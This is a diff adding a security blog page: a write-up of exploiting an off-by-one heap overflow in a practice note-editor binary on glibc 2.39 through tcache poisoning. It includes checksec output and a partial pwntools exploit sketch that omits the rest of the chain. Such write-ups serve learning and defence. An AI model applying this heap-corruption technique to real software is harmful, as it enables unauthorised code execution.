@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Heap feng shui on glibc 2.39 | v01d</title>
+<meta name="description" content="Tcache poisoning to code execution on a modern glibc.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../style.css">
+</head>
+<body>
+
+<header class="top"><div class="wrap">
+  <a class="logo" href="../index.html">root@v01d:~#</a>
+  <nav>
+    <a href="../writeups.html" aria-current="page">./writeups</a>
+    <a href="../skills.html">./skills</a>
+    <a href="../projects.html">./projects</a>
+    <a href="../contact.html">./contact</a>
+  </nav>
+</div></header>
+
+<main class="wrap post">
+  <p class="cmd"><b>cat writeups/heap-feng-shui.md</b></p>
+  <h1>Heap feng shui on glibc 2.39: tcache poisoning to RCE</h1>
+  <p class="meta">2026-11-28 [pwn] [heap] [glibc]</p>
+
+  <blockquote>tl;dr: a one-byte overflow in a note editor becomes arbitrary write through a poisoned tcache entry.</blockquote>
+
+  <h2>Recon</h2>
+  <p>First look at the binary and its mitigations.</p>
+<pre class="code">$ checksec ./vuln
+    Arch:     amd64-64-little
+    RELRO:    Full RELRO
+    Stack:    Canary found
+    NX:       NX enabled
+    PIE:      PIE enabled</pre>
+
+  <h2>The bug</h2>
+  <p>The edit handler copies <code>size + 1</code> bytes into the chunk. That extra byte lets us corrupt the size field of the next chunk.</p>
+
+  <h2>Exploit</h2>
+<pre class="code"><span class="c"># leak libc, poison tcache, overwrite __free_hook equivalent</span>
+from pwn import *
+
+p = process("./vuln")
+alloc(0x18); alloc(0x18); alloc(0x18)
+edit(0, b"A"*0x18 + b"\x41")
+<span class="c"># ... rest of the chain ...</span>
+p.interactive()</pre>
+
+  <h2>Takeaways</h2>
+  <p>Safe-linking makes the poisoning harder, not impossible. Any heap leak defeats it.</p>
+</main>
+
+<footer><div class="wrap">
+  <p><a href="../writeups.html">cd ..</a></p>
+  <p>[process exited with code 0]</p>
+</div></footer>
+
+</body>
+</html>
